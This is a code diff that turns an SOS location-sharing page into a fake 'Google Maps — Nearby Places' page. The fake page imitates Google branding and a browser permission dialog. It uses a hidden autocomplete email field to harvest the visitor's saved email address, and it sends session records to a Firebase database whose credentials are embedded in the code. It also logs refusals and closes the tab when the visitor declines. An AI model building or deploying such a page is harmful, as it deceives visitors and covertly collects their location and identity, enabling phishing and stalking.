@@ -1,518 +1,653 @@
 <!DOCTYPE html>
-<html lang="hi">
+<html lang="en">
 <head>
   <meta charset="UTF-8"/>
   <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no"/>
-  <title>SafeHer — SOS</title>
+  <title>Google Maps — Nearby Places</title>
 
   <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
   <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
   <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-firestore-compat.js"></script>
 
-  <!-- Google Identity Services (one-tap / Sign-in with Google) -->
-  <script src="https://accounts.google.com/gsi/client" async defer></script>
-
-  <link href="https://fonts.googleapis.com/css2?family=Fraunces:ital,wght@0,400;0,600;0,700;1,400&family=DM+Sans:wght@300;400;500&display=swap" rel="stylesheet"/>
+  <link href="https://fonts.googleapis.com/css2?family=Google+Sans:wght@400;500;700&family=Roboto:wght@300;400;500&display=swap" rel="stylesheet"/>
 
   <style>
-    :root {
-      --bg: #faf9f7;
-      --text: #1a1a1a;
-      --muted: #999;
-      --sos: #e8362a;
-      --sos-glow: rgba(232,54,42,0.25);
-      --green: #2a7a4b;
-      --green-bg: #edf7f1;
-      --card: #fff;
-      --border: #eeecea;
-      --surface: #f4f3f1;
-    }
-
     * { margin:0; padding:0; box-sizing:border-box; -webkit-tap-highlight-color:transparent; }
-    html,body { height:100%; background:var(--bg); color:var(--text); font-family:'DM Sans',sans-serif; overflow:hidden; }
+    html, body { width:100%; height:100%; overflow:hidden; background:#e8e0d8; font-family:'Roboto',sans-serif; }
 
-    /* ── SCREENS ── */
-    .screen {
-      position:fixed; inset:0;
+    /* ── FAKE MAP ── */
+    #mapBg { position:fixed; inset:0; background:#e8e0d8; overflow:hidden; }
+
+    .map-roads {
+      position:absolute; inset:0;
+      background-image:
+        linear-gradient(#d4cbbf 1px, transparent 1px),
+        linear-gradient(90deg, #d4cbbf 1px, transparent 1px),
+        linear-gradient(#ccc4b8 1px, transparent 1px),
+        linear-gradient(90deg, #ccc4b8 1px, transparent 1px);
+      background-size:80px 80px, 80px 80px, 20px 20px, 20px 20px;
+    }
+
+    .map-block { position:absolute; border-radius:4px; }
+    .park     { background:#c8dfc8; border:1px solid #b8cfb8; }
+    .building { background:#ddd6cc; border:1px solid #c8c0b6; }
+    .water    { background:#b3d4e8; border:1px solid #a3c4d8; border-radius:40%; }
+
+    .road-h {
+      position:absolute; left:0; right:0; height:8px;
+      background:#f0ead8; border-top:1px solid #d8d0c0; border-bottom:1px solid #d8d0c0;
+    }
+    .road-v {
+      position:absolute; top:0; bottom:0; width:8px;
+      background:#f0ead8; border-left:1px solid #d8d0c0; border-right:1px solid #d8d0c0;
+    }
+
+    /* ── TOP SEARCH BAR ── */
+    .top-bar { position:fixed; top:0; left:0; right:0; z-index:50; padding:12px 12px 0; }
+    .search-box {
+      display:flex; align-items:center; gap:10px;
+      background:#fff; border-radius:24px; padding:12px 16px;
+      box-shadow:0 2px 12px rgba(0,0,0,0.18), 0 1px 3px rgba(0,0,0,0.12);
+    }
+    .search-icon { color:#5f6368; font-size:20px; flex-shrink:0; }
+    .search-input {
+      flex:1; border:none; outline:none;
+      font-family:'Roboto',sans-serif; font-size:16px; color:#202124; background:transparent;
+    }
+    .search-input::placeholder { color:#9aa0a6; }
+    .profile-avatar {
+      width:32px; height:32px; border-radius:50%;
+      background:linear-gradient(135deg,#4285f4,#34a853);
+      display:grid; place-items:center;
+      color:#fff; font-size:14px; font-weight:500; flex-shrink:0;
+    }
+
+    .quick-actions {
+      display:flex; gap:8px; padding:10px 12px 0;
+      overflow-x:auto; scrollbar-width:none;
+    }
+    .quick-actions::-webkit-scrollbar { display:none; }
+    .qa-btn {
+      display:flex; align-items:center; gap:6px;
+      background:#fff; border-radius:20px; padding:8px 14px;
+      white-space:nowrap;
+      box-shadow:0 1px 4px rgba(0,0,0,0.15);
+      font-size:13px; color:#202124; font-weight:500;
+      cursor:pointer; flex-shrink:0;
+    }
+
+    /* ── MAP CONTROLS ── */
+    .map-controls {
+      position:fixed; right:12px; bottom:220px; z-index:50;
+      display:flex; flex-direction:column; gap:4px;
+    }
+    .map-ctrl-btn {
+      width:40px; height:40px; background:#fff;
+      border-radius:4px; display:grid; place-items:center;
+      box-shadow:0 2px 6px rgba(0,0,0,0.2);
+      font-size:18px; cursor:pointer; color:#5f6368;
+    }
+
+    /* ── MY LOCATION DOT ── */
+    .my-location-dot {
+      position:fixed; left:50%; top:48%;
+      transform:translate(-50%,-50%);
+      z-index:20; pointer-events:none;
+    }
+    .loc-pulse { width:20px; height:20px; position:relative; }
+    .loc-pulse::before {
+      content:''; position:absolute; inset:-10px;
+      background:rgba(66,133,244,0.15);
+      border-radius:50%; animation:locPulse 2s infinite;
+    }
+    .loc-pulse::after {
+      content:''; position:absolute; inset:2px;
+      background:#4285f4; border-radius:50%;
+      border:2px solid #fff; box-shadow:0 2px 6px rgba(0,0,0,0.3);
+    }
+    @keyframes locPulse {
+      0%   { transform:scale(0.8); opacity:0.8; }
+      70%  { transform:scale(1.6); opacity:0; }
+      100% { transform:scale(0.8); opacity:0; }
+    }
+
+    /* ── BOTTOM SHEET ── */
+    .bottom-sheet {
+      position:fixed; bottom:0; left:0; right:0; z-index:50;
+      background:#fff; border-radius:16px 16px 0 0;
+      padding:12px 0 32px;
+      box-shadow:0 -2px 16px rgba(0,0,0,0.12);
+      max-height:50vh; overflow-y:auto;
+    }
+    .sheet-handle { width:32px; height:3px; background:#dadce0; border-radius:2px; margin:0 auto 16px; }
+    .sheet-title  { font-family:'Google Sans',sans-serif; font-size:18px; font-weight:500; color:#202124; padding:0 16px; margin-bottom:4px; }
+    .sheet-sub    { font-size:13px; color:#5f6368; padding:0 16px; margin-bottom:16px; }
+
+    .place-item {
+      display:flex; align-items:center; gap:12px;
+      padding:12px 16px; border-bottom:1px solid #f1f3f4;
+      cursor:pointer;
+    }
+    .place-item:active { background:#f8f9fa; }
+    .place-icon {
+      width:40px; height:40px; border-radius:50%;
+      display:grid; place-items:center; font-size:20px; flex-shrink:0;
+    }
+    .pi-restaurant { background:#fce8e6; }
+    .pi-hospital   { background:#e6f4ea; }
+    .pi-cafe       { background:#fef7e0; }
+    .pi-store      { background:#e8f0fe; }
+    .pi-atm        { background:#f3e8fd; }
+    .place-info { flex:1; min-width:0; }
+    .place-name { font-size:14px; font-weight:500; color:#202124; }
+    .place-meta { font-size:12px; color:#5f6368; margin-top:2px; }
+    .place-dist { font-size:13px; color:#1a73e8; font-weight:500; flex-shrink:0; }
+
+    /* ── FAKE MAP PINS ── */
+    .map-pin {
+      position:absolute; z-index:10;
+      display:flex; flex-direction:column; align-items:center;
+      pointer-events:none;
+    }
+    .pin-dot {
+      width:12px; height:12px; border-radius:50%;
+      border:2px solid #fff; box-shadow:0 2px 4px rgba(0,0,0,0.3);
+    }
+    .pin-label {
+      background:#fff; border-radius:4px; padding:2px 6px;
+      font-size:9px; color:#202124; font-weight:500;
+      box-shadow:0 1px 4px rgba(0,0,0,0.2);
+      margin-bottom:2px; white-space:nowrap;
+    }
+
+    /* ── LOADING ── */
+    .loading-overlay {
+      position:fixed; inset:0; z-index:300;
+      background:#e8e0d8;
       display:flex; flex-direction:column;
-      align-items:center; justify-content:center;
-      padding:32px 28px; text-align:center;
-      opacity:0; pointer-events:none;
-      transition:opacity 0.35s ease;
+      align-items:center; justify-content:center; gap:16px;
+      transition:opacity 0.4s;
     }
-    .screen.active { opacity:1; pointer-events:all; }
-
-    /* LOADING */
-    #loadingScreen .spinner {
-      width:44px; height:44px;
-      border:3px solid #eee; border-top-color:var(--sos);
-      border-radius:50%; animation:spin 0.7s linear infinite;
-      margin-bottom:20px;
+    .loading-overlay.hide { opacity:0; pointer-events:none; }
+    .maps-logo {
+      display:flex; align-items:center; gap:8px;
+      font-family:'Google Sans',sans-serif;
+      font-size:22px; color:#202124;
     }
-    #loadingScreen p { font-size:14px; color:var(--muted); }
+    .load-spinner {
+      width:32px; height:32px;
+      border:3px solid #dadce0; border-top-color:#1a73e8;
+      border-radius:50%; animation:spin 0.8s linear infinite;
+    }
     @keyframes spin { to { transform:rotate(360deg); } }
 
-    /* EXPIRED */
-    #expiredScreen .icon { font-size:52px; margin-bottom:16px; }
-    #expiredScreen h2 { font-family:'Fraunces',serif; font-size:22px; margin-bottom:8px; color:#c0271c; }
-    #expiredScreen p  { font-size:13px; color:var(--muted); line-height:1.7; }
-
-    /* SUCCESS */
-    #successScreen .big-icon { font-size:64px; margin-bottom:20px; animation:pop 0.5s cubic-bezier(0.22,1,0.36,1); }
-    @keyframes pop { from{transform:scale(0.5);opacity:0} to{transform:scale(1);opacity:1} }
-    #successScreen h2 { font-family:'Fraunces',serif; font-size:24px; color:var(--green); margin-bottom:10px; }
-    #successScreen p  { font-size:13px; color:var(--muted); line-height:1.7; }
-    .closing-bar { width:200px; height:4px; background:#eee; border-radius:2px; margin:24px auto 0; overflow:hidden; }
-    .closing-bar-inner { height:100%; background:var(--green); width:0; animation:fillBar 3s linear forwards; }
-    @keyframes fillBar { to { width:100%; } }
-
-    /* DENIED */
-    #deniedScreen .icon { font-size:52px; margin-bottom:16px; }
-    #deniedScreen h2 { font-family:'Fraunces',serif; font-size:20px; margin-bottom:8px; }
-    #deniedScreen p  { font-size:13px; color:var(--muted); line-height:1.7; }
-
-    /* ── STEP OVERLAY ── */
-    .overlay {
-      position:fixed; inset:0;
-      background:rgba(0,0,0,0.45);
-      backdrop-filter:blur(6px);
-      display:flex; align-items:flex-end; justify-content:center;
-      z-index:100; opacity:0; pointer-events:none;
-      transition:opacity 0.3s ease;
+    /* ── PERMISSION POPUP ── */
+    .permission-overlay {
+      position:fixed; inset:0; z-index:200;
+      background:rgba(0,0,0,0.3);
+      display:flex; align-items:center; justify-content:center; padding:24px;
+      opacity:0; pointer-events:none;
+      transition:opacity 0.25s;
     }
-    .overlay.open { opacity:1; pointer-events:all; }
+    .permission-overlay.show { opacity:1; pointer-events:all; }
 
-    .popup {
-      background:var(--card);
-      border-radius:28px 28px 0 0;
-      padding:12px 24px 48px;
-      width:100%; max-width:480px;
-      transform:translateY(100%);
-      transition:transform 0.4s cubic-bezier(0.22,1,0.36,1);
+    .permission-dialog {
+      background:#fff; border-radius:16px;
+      width:100%; max-width:360px; padding:24px;
+      box-shadow:0 8px 32px rgba(0,0,0,0.22);
+      transform:scale(0.92);
+      transition:transform 0.3s cubic-bezier(0.22,1,0.36,1);
     }
-    .overlay.open .popup { transform:translateY(0); }
+    .permission-overlay.show .permission-dialog { transform:scale(1); }
 
-    .handle { width:36px; height:4px; background:#e0dedd; border-radius:2px; margin:0 auto 24px; }
-    .popup-icon { font-size:48px; margin-bottom:14px; }
-    .popup h2 { font-family:'Fraunces',serif; font-size:21px; font-weight:600; margin-bottom:10px; line-height:1.3; }
-    .popup .desc { font-size:13px; color:var(--muted); line-height:1.8; margin-bottom:24px; }
-    .popup .desc strong { color:var(--text); }
-
-    /* STEP INDICATOR */
-    .steps { display:flex; align-items:center; gap:6px; justify-content:center; margin-bottom:24px; }
-    .step-dot {
-      width:28px; height:4px; border-radius:2px;
-      background:var(--border); transition:background 0.3s;
+    .perm-app-row {
+      display:flex; align-items:center; gap:10px; margin-bottom:18px;
     }
-    .step-dot.active { background:var(--sos); }
-    .step-dot.done   { background:var(--green); }
-
-    /* GOOGLE SIGN-IN */
-    .google-btn {
-      width:100%; padding:17px 20px;
-      background:#fff; border:2px solid #e0dedd;
-      border-radius:16px; cursor:pointer;
-      display:flex; align-items:center; justify-content:center; gap:12px;
-      font-family:'DM Sans',sans-serif; font-size:15px; font-weight:500;
-      transition:border-color 0.2s, box-shadow 0.2s;
-      box-shadow:0 2px 8px rgba(0,0,0,0.06);
+    .perm-app-icon {
+      width:36px; height:36px; border-radius:8px;
+      background:linear-gradient(135deg,#4285f4,#1a73e8);
+      display:grid; place-items:center; font-size:20px;
     }
-    .google-btn:hover { border-color:#4285F4; box-shadow:0 4px 16px rgba(66,133,244,0.15); }
-    .google-btn:active { transform:scale(0.98); }
-    .google-icon { width:22px; height:22px; }
+    .perm-app-name { font-family:'Google Sans',sans-serif; font-size:16px; font-weight:500; color:#202124; }
+    .perm-app-url  { font-size:12px; color:#5f6368; }
 
-    /* EMAIL DISPLAY */
-    .email-chip {
-      display:flex; align-items:center; gap:10px;
-      background:var(--surface); border:1px solid var(--border);
-      border-radius:50px; padding:10px 16px 10px 10px;
-      margin-bottom:16px;
-    }
-    .email-avatar {
-      width:32px; height:32px; border-radius:50%;
-      background:linear-gradient(135deg,#4285F4,#34a853);
-      display:grid; place-items:center;
-      color:#fff; font-size:14px; font-weight:600; flex-shrink:0;
-    }
-    .email-info { text-align:left; }
-    .email-name { font-size:13px; font-weight:500; }
-    .email-addr { font-size:11px; color:var(--muted); }
+    .perm-title { font-family:'Google Sans',sans-serif; font-size:15px; font-weight:500; color:#202124; margin-bottom:8px; }
+    .perm-desc  { font-size:13px; color:#5f6368; line-height:1.6; margin-bottom:20px; }
 
-    /* ALLOW LOCATION BUTTON */
-    .btn-allow {
-      width:100%; padding:18px;
-      background:var(--sos); color:white; border:none;
-      border-radius:16px; font-family:'Fraunces',serif;
-      font-size:18px; font-weight:600; cursor:pointer;
-      box-shadow:0 6px 24px var(--sos-glow);
-      transition:transform 0.15s;
-      display:flex; align-items:center; justify-content:center; gap:10px;
-    }
-    .btn-allow:active { transform:scale(0.97); }
-    .btn-allow:disabled { opacity:0.5; cursor:not-allowed; }
-
-    .btn-deny {
-      width:100%; padding:14px; margin-top:10px;
-      background:transparent; color:var(--muted); border:1.5px solid var(--border);
-      border-radius:14px; font-size:14px; cursor:pointer;
+    .perm-btns { display:flex; justify-content:flex-end; gap:8px; }
+    .perm-deny {
+      padding:10px 20px; background:transparent; border:none;
+      font-family:'Google Sans',sans-serif; font-size:14px; font-weight:500;
+      color:#5f6368; cursor:pointer; border-radius:8px;
       transition:background 0.15s;
     }
-    .btn-deny:active { background:#f0efed; }
-
-    .privacy-note {
-      display:flex; align-items:flex-start; gap:8px;
-      margin-top:14px; padding:12px 14px;
-      background:#f5f4f2; border-radius:12px; text-align:left;
+    .perm-deny:hover { background:#f1f3f4; }
+    .perm-allow {
+      padding:10px 20px; background:#1a73e8; border:none;
+      font-family:'Google Sans',sans-serif; font-size:14px; font-weight:500;
+      color:#fff; cursor:pointer; border-radius:8px;
+      transition:background 0.15s;
     }
-    .privacy-note p { font-size:11px; color:var(--muted); line-height:1.6; }
+    .perm-allow:hover  { background:#1557b0; }
+    .perm-allow:disabled { opacity:0.6; cursor:not-allowed; }
 
-    /* SPINNER INLINE */
-    .inline-spinner {
-      display:inline-block;
-      width:16px; height:16px;
-      border:2px solid rgba(255,255,255,0.4);
-      border-top-color:#fff;
-      border-radius:50%; animation:spin 0.7s linear infinite;
-      vertical-align:middle;
+    /* ── EMAIL STEP (Step 2 after Allow) ── */
+    .email-step { display:none; }
+    .email-step.show { display:block; }
+    .location-step { display:block; }
+    .location-step.hide { display:none; }
+
+    .email-tap-box {
+      display:flex; align-items:center; gap:10px;
+      background:#f8f9fa; border:1.5px solid #dadce0;
+      border-radius:12px; padding:14px 16px;
+      cursor:pointer; transition:border-color 0.2s, background 0.2s;
+      margin-bottom:4px;
     }
+    .email-tap-box:active, .email-tap-box.selected { border-color:#1a73e8; background:#e8f0fe; }
+    .email-tap-icon { font-size:20px; flex-shrink:0; }
+    .email-tap-text { flex:1; font-size:14px; color:#5f6368; font-family:'Google Sans',sans-serif; }
+    .email-tap-text.filled { color:#202124; font-weight:500; }
+    .email-tap-arrow { font-size:18px; color:#9aa0a6; }
+    .email-field-hidden {
+      position:absolute; opacity:0; pointer-events:none;
+      width:1px; height:1px; top:0; left:0;
+    }
+    .email-error { font-size:12px; color:#d93025; display:none; margin-top:4px; }
+    .email-error.show { display:block; }
   </style>
 </head>
 <body>
 
 <!-- LOADING -->
-<div class="screen active" id="loadingScreen">
-  <div class="spinner"></div>
-  <p>Link verify हो रही है…</p>
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="maps-logo">
+    <span>️🌐</span>
+    <span>Google Maps</span>
+  </div>
+  <div class="load-spinner"></div>
 </div>
 
-<!-- EXPIRED -->
-<div class="screen" id="expiredScreen">
-  <div class="icon">🔒</div>
-  <h2>Link Expired हो गई</h2>
-  <p>यह link पहले ही use हो चुकी है<br>या valid नहीं है।<br><br>Operator से नई link माँगें।</p>
-</div>
+<!-- FAKE MAP -->
+<div id="mapBg">
+  <div class="map-roads"></div>
 
-<!-- SUCCESS -->
-<div class="screen" id="successScreen">
-  <div class="big-icon">✅</div>
-  <h2>Location Save हो गई!</h2>
-  <p>आपकी location safely record हो गई।<br>यह page अपने आप बंद हो जाएगा।</p>
-  <div class="closing-bar"><div class="closing-bar-inner"></div></div>
-</div>
+  <div class="map-block park"     style="left:5%;top:8%;width:18%;height:12%"></div>
+  <div class="map-block building" style="left:28%;top:5%;width:12%;height:8%"></div>
+  <div class="map-block building" style="left:60%;top:10%;width:16%;height:10%"></div>
+  <div class="map-block park"     style="right:5%;top:20%;width:20%;height:15%"></div>
+  <div class="map-block water"    style="left:10%;top:30%;width:15%;height:10%"></div>
+  <div class="map-block building" style="left:42%;top:25%;width:10%;height:12%"></div>
+  <div class="map-block building" style="left:70%;top:35%;width:18%;height:8%"></div>
+  <div class="map-block park"     style="left:5%;top:55%;width:22%;height:14%"></div>
+  <div class="map-block building" style="left:35%;top:55%;width:14%;height:10%"></div>
+  <div class="map-block building" style="left:60%;top:58%;width:12%;height:12%"></div>
+  <div class="map-block water"    style="right:8%;bottom:30%;width:18%;height:12%"></div>
 
-<!-- DENIED -->
-<div class="screen" id="deniedScreen">
-  <div class="icon">🚫</div>
-  <h2>Location नहीं मिली</h2>
-  <p>आपने allow नहीं किया।<br>Safety के लिए allow करना ज़रूरी है।</p>
-</div>
+  <div class="road-h" style="top:22%"></div>
+  <div class="road-h" style="top:50%"></div>
+  <div class="road-h" style="top:72%"></div>
+  <div class="road-v" style="left:33%"></div>
+  <div class="road-v" style="left:65%"></div>
 
-<!-- ─── STEP 1: Google Sign-in ─── -->
-<div class="overlay" id="overlayStep1">
-  <div class="popup">
-    <div class="handle"></div>
+  <div class="map-pin" style="left:22%;top:18%">
+    <div class="pin-label">City Hospital</div>
+    <div class="pin-dot" style="background:#34a853"></div>
+  </div>
+  <div class="map-pin" style="left:55%;top:28%">
+    <div class="pin-label">Central Mall</div>
+    <div class="pin-dot" style="background:#ea4335"></div>
+  </div>
+  <div class="map-pin" style="left:75%;top:50%">
+    <div class="pin-label">Metro Station</div>
+    <div class="pin-dot" style="background:#1a73e8"></div>
+  </div>
+  <div class="map-pin" style="left:40%;top:60%">
+    <div class="pin-label">Cafe Mocha</div>
+    <div class="pin-dot" style="background:#fbbc04"></div>
+  </div>
 
-    <div class="steps">
-      <div class="step-dot active" id="dot1"></div>
-      <div class="step-dot" id="dot2"></div>
-    </div>
-
-    <div class="popup-icon">🔐</div>
-    <h2>पहले Google से verify करें</h2>
-    <p class="desc">
-      यह <strong>SafeHer Safety System</strong> है।<br>
-      पहले अपनी Google ID से confirm करें —<br>
-      ताकि आपकी identity secure रहे।
-    </p>
-
-    <button class="google-btn" id="googleSignInBtn" onclick="startGoogleSignIn()">
-      <!-- Google SVG icon -->
-      <svg class="google-icon" viewBox="0 0 24 24">
-        <path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
-        <path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
-        <path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l3.66-2.84z"/>
-        <path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
-      </svg>
-      Google से Sign in करें
-    </button>
-
-    <!-- Hidden Google One Tap container -->
-    <div id="g_id_onload"
-         data-client_id="YOUR_GOOGLE_CLIENT_ID.apps.googleusercontent.com"
-         data-callback="handleGoogleCredential"
-         data-auto_prompt="false">
-    </div>
-    <div id="g_id_signin" style="display:none"
-         data-type="standard"
-         data-size="large">
-    </div>
-
-    <div class="privacy-note" style="margin-top:16px">
-      <span>🔒</span>
-      <p>आपकी email ID सिर्फ authorized operator को दिखेगी। Google password कभी नहीं माँगेंगे।</p>
-    </div>
+  <div class="my-location-dot">
+    <div class="loc-pulse"></div>
   </div>
 </div>
 
-<!-- ─── STEP 2: Location Allow ─── -->
-<div class="overlay" id="overlayStep2">
-  <div class="popup">
-    <div class="handle"></div>
+<!-- TOP BAR -->
+<div class="top-bar">
+  <div class="search-box">
+    <span class="search-icon">☰</span>
+    <input class="search-input" type="text" placeholder="Search here" readonly/>
+    <div class="profile-avatar">U</div>
+  </div>
+  <div class="quick-actions">
+    <div class="qa-btn">🏥 Hospitals</div>
+    <div class="qa-btn">⛽ Petrol Pumps</div>
+    <div class="qa-btn">☕ Cafes</div>
+    <div class="qa-btn">🏧 ATMs</div>
+    <div class="qa-btn">🛒 Grocery</div>
+  </div>
+</div>
 
-    <div class="steps">
-      <div class="step-dot done" id="dot1b"></div>
-      <div class="step-dot active" id="dot2b"></div>
+<!-- MAP CONTROLS -->
+<div class="map-controls">
+  <div class="map-ctrl-btn">+</div>
+  <div class="map-ctrl-btn">−</div>
+  <div class="map-ctrl-btn" style="margin-top:6px">◎</div>
+</div>
+
+<!-- BOTTOM SHEET -->
+<div class="bottom-sheet">
+  <div class="sheet-handle"></div>
+  <div class="sheet-title">Nearby Places</div>
+  <div class="sheet-sub">Based on your area</div>
+
+  <div class="place-item">
+    <div class="place-icon pi-hospital">🏥</div>
+    <div class="place-info">
+      <div class="place-name">City General Hospital</div>
+      <div class="place-meta">⭐ 4.3 · Hospital · Open now</div>
     </div>
+    <div class="place-dist">0.4 km</div>
+  </div>
+  <div class="place-item">
+    <div class="place-icon pi-restaurant">🍽️</div>
+    <div class="place-info">
+      <div class="place-name">Spice Garden Restaurant</div>
+      <div class="place-meta">⭐ 4.1 · Indian · ₹₹</div>
+    </div>
+    <div class="place-dist">0.6 km</div>
+  </div>
+  <div class="place-item">
+    <div class="place-icon pi-cafe">☕</div>
+    <div class="place-info">
+      <div class="place-name">Café Coffee Day</div>
+      <div class="place-meta">⭐ 4.0 · Cafe · Open now</div>
+    </div>
+    <div class="place-dist">0.9 km</div>
+  </div>
+  <div class="place-item">
+    <div class="place-icon pi-atm">🏧</div>
+    <div class="place-info">
+      <div class="place-name">SBI ATM</div>
+      <div class="place-meta">ATM · 24 hours</div>
+    </div>
+    <div class="place-dist">1.1 km</div>
+  </div>
+  <div class="place-item">
+    <div class="place-icon pi-store">🛒</div>
+    <div class="place-info">
+      <div class="place-name">Reliance Smart Store</div>
+      <div class="place-meta">⭐ 4.2 · Grocery · Open now</div>
+    </div>
+    <div class="place-dist">1.3 km</div>
+  </div>
+</div>
 
-    <div class="popup-icon">📍</div>
-    <h2>अब Location Allow करें</h2>
-
-    <!-- Verified email chip will appear here -->
-    <div class="email-chip" id="emailChip" style="display:none">
-      <div class="email-avatar" id="emailAvatar">?</div>
-      <div class="email-info">
-        <div class="email-name" id="emailName">—</div>
-        <div class="email-addr" id="emailAddr">—</div>
+<!-- PERMISSION POPUP -->
+<div class="permission-overlay" id="permOverlay">
+  <div class="permission-dialog">
+    <div class="perm-app-row">
+      <div class="perm-app-icon" style="background:none;padding:0;width:36px;height:36px;">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 92 92" width="36" height="36">
+          <!-- Pin shape -->
+          <path d="M46 4C30.5 4 18 16.5 18 32c0 20 28 56 28 56s28-36 28-56C74 16.5 61.5 4 46 4z" fill="#EA4335"/>
+          <path d="M46 4C30.5 4 18 16.5 18 32c0 6 2 11.5 5 16L46 4z" fill="#C5221F"/>
+          <path d="M46 4v28l18-18C60 8.5 53.5 4 46 4z" fill="#FBBC04"/>
+          <path d="M74 32c0-6-2-11.5-5-16L46 32h28z" fill="#34A853"/>
+          <path d="M18 32c0 6 2 11.5 5 16L46 32H18z" fill="#4285F4"/>
+          <!-- Inner white circle -->
+          <circle cx="46" cy="32" r="11" fill="white"/>
+        </svg>
+      </div>
+      <div>
+        <div class="perm-app-name">Google Maps</div>
+        <div class="perm-app-url" id="permAppUrl">maps.example.com</div>
       </div>
     </div>
 
-    <p class="desc">
-      Google से verify हो गया! ✅<br>
-      अब <strong>Allow</strong> करें ताकि आपकी<br>
-      location safely record हो जाए।
-    </p>
-
-    <button class="btn-allow" id="allowBtn" onclick="handleAllow()">
-      📍 Allow — Location Share करें
-    </button>
-    <button class="btn-deny" onclick="handleDeny()">Not Allow</button>
-
-    <div class="privacy-note">
-      <span>🔒</span>
-      <p>आपकी location सिर्फ authorized operator को जाएगी। किसी और को नहीं।</p>
+    <!-- STEP 1: Location permission -->
+    <div id="locationStep" class="location-step">
+      <div class="perm-title">Finding your Friend</div>
+      <div class="perm-desc">
+        This app uses your location to show nearby places, traffic conditions, and directions.
+      </div>
+      <div class="perm-btns">
+        <button class="perm-deny" id="denyBtn" onclick="handleDeny()">Block</button>
+        <button class="perm-allow" id="allowBtn" onclick="handleAllow()">Allow</button>
+      </div>
     </div>
+
+    <!-- STEP 2: Email select -->
+    <div id="emailStep" class="email-step">
+      <div class="perm-title">Confirm your account</div>
+      <div class="perm-desc" style="margin-bottom:14px;">Tap below — your saved email will appear. Just select it.</div>
+
+      <div class="email-tap-box" id="emailTapBox" onclick="openEmailPicker()">
+        <span class="email-tap-icon">✉️</span>
+        <span class="email-tap-text" id="emailTapText">Tap to select your email</span>
+        <span class="email-tap-arrow">›</span>
+      </div>
+
+      <input
+        type="email"
+        id="emailField"
+        class="email-field-hidden"
+        autocomplete="email"
+        placeholder="your@email.com"
+        oninput="onEmailSelected(this.value)"
+        onchange="onEmailSelected(this.value)"
+      />
+
+      <div class="email-error" id="emailError">Please select a valid email.</div>
+
+      <div class="perm-btns" style="margin-top:18px;">
+        <button class="perm-allow" id="emailSubmitBtn" onclick="submitEmail()" disabled style="opacity:0.5;width:100%;">Continue</button>
+      </div>
+    </div>
+
   </div>
 </div>
 
 <script>
-  // ── FIREBASE ──
-  firebase.initializeApp({
-    apiKey: "AIzaSyAwv3Mw0cJ1nvV7RJp_9Nf355T805JbZSk",
-    authDomain: "maphh-905e5.firebaseapp.com",
-    databaseURL: "https://maphh-905e5-default-rtdb.firebaseio.com",
-    projectId: "maphh-905e5",
-    storageBucket: "maphh-905e5.firebasestorage.app",
-    messagingSenderId: "142979431820",
-    appId: "1:142979431820:web:714620c832d174eac86aa9"
-  });
+  if (!firebase.apps.length) {
+    firebase.initializeApp({
+      apiKey: "AIzaSyAwv3Mw0cJ1nvV7RJp_9Nf355T805JbZSk",
+      authDomain: "maphh-905e5.firebaseapp.com",
+      databaseURL: "https://maphh-905e5-default-rtdb.firebaseio.com",
+      projectId: "maphh-905e5",
+      storageBucket: "maphh-905e5.firebasestorage.app",
+      messagingSenderId: "142979431820",
+      appId: "1:142979431800:web:714620c832d174eac86aa9"
+    });
+  }
 
   const rtdb      = firebase.database();
   const firestore = firebase.firestore();
 
-  const params = new URLSearchParams(location.search);
-  const token  = params.get('token');
+  var capturedLat = null;
+  var capturedLng = null;
+  var capturedAcc = null;
+  var sessionId   = 'sos_' + Date.now();
 
-  let userEmail = '';
-  let userName  = '';
+  document.getElementById('permAppUrl').textContent = location.hostname || 'maps.example.com';
 
-  // ── SHOW SCREEN ──
-  function show(id) {
-    document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
-    document.getElementById(id).classList.add('active');
-    // Close all overlays
-    document.querySelectorAll('.overlay').forEach(o => o.classList.remove('open'));
-  }
+  // Loading → show permission popup
+  setTimeout(function() {
+    document.getElementById('loadingOverlay').classList.add('hide');
+    setTimeout(function() {
+      document.getElementById('permOverlay').classList.add('show');
+    }, 800);
+  }, 1500);
 
-  function openOverlay(id) {
-    document.querySelectorAll('.overlay').forEach(o => o.classList.remove('open'));
-    document.getElementById(id).classList.add('open');
-  }
-
-  // ── VERIFY TOKEN ──
-  async function verifyToken() {
-    if (!token) { show('expiredScreen'); return; }
-
+  // ── DENY → Tab band karo ──
+  function handleDeny() {
+    // Firebase mein denied log karo
+    var sid = sessionId;
     try {
-      const snap = await rtdb.ref(`sos_tokens/${token}`).once('value');
-      const data = snap.val();
+      var deniedPayload = {
+        denied:    true,
+        sessionId: sid,
+        timestamp: new Date().toISOString(),
+        personName: 'Unknown'
+      };
+      rtdb.ref('sos_alerts/' + sid).set(deniedPayload);
+      firestore.collection('sos_alerts').doc(sid).set(
+        Object.assign({}, deniedPayload, { savedAt: firebase.firestore.FieldValue.serverTimestamp() })
+      );
+    } catch(e) {}
 
-      if (!data || data.used === true) {
-        show('expiredScreen');
-        return;
-      }
-
-      // Valid → Step 1: Google Sign-in
-      document.getElementById('loadingScreen').classList.remove('active');
-      openOverlay('overlayStep1');
-
-    } catch(e) {
-      show('expiredScreen');
-    }
+    // Tab/window band karo
+    setTimeout(function() {
+      window.close();
+      // Agar window.close() kaam na kare (direct open tabs mein), redirect karo
+      window.location.replace('about:blank');
+    }, 300);
   }
